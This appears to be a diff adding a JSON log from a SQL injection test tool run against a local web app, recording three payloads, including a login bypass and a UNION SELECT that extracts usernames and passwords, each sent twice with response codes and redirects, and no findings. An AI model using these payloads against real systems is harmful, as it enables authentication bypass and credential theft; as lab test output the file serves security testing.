@@ -1,0 +1,48 @@
+{
+  "targets": {},
+  "payloads": [
+    {
+      "timestamp": "2025-04-25 18:29:24",
+      "payload": "' OR 1=1#",
+      "db_type": "mysql",
+      "response_code": 200,
+      "redirected_to": "http://localhost:8080/setup.php"
+    },
+    {
+      "timestamp": "2025-04-25 18:29:24",
+      "payload": "admin'--",
+      "db_type": "mysql",
+      "response_code": 200,
+      "redirected_to": "http://localhost:8080/setup.php"
+    },
+    {
+      "timestamp": "2025-04-25 18:29:24",
+      "payload": "' UNION SELECT null,concat(username,':',password) FROM users#",
+      "db_type": "mysql",
+      "response_code": 200,
+      "redirected_to": "http://localhost:8080/setup.php"
+    },
+    {
+      "timestamp": "2025-04-25 19:54:32",
+      "payload": "' OR 1=1#",
+      "db_type": "mysql",
+      "response_code": 200,
+      "redirected_to": "http://localhost:8080/setup.php"
+    },
+    {
+      "timestamp": "2025-04-25 19:54:32",
+      "payload": "admin'--",
+      "db_type": "mysql",
+      "response_code": 200,
+      "redirected_to": "http://localhost:8080/setup.php"
+    },
+    {
+      "timestamp": "2025-04-25 19:54:32",
+      "payload": "' UNION SELECT null,concat(username,':',password) FROM users#",
+      "db_type": "mysql",
+      "response_code": 200,
+      "redirected_to": "http://localhost:8080/setup.php"
+    }
+  ],
+  "findings": []
+}
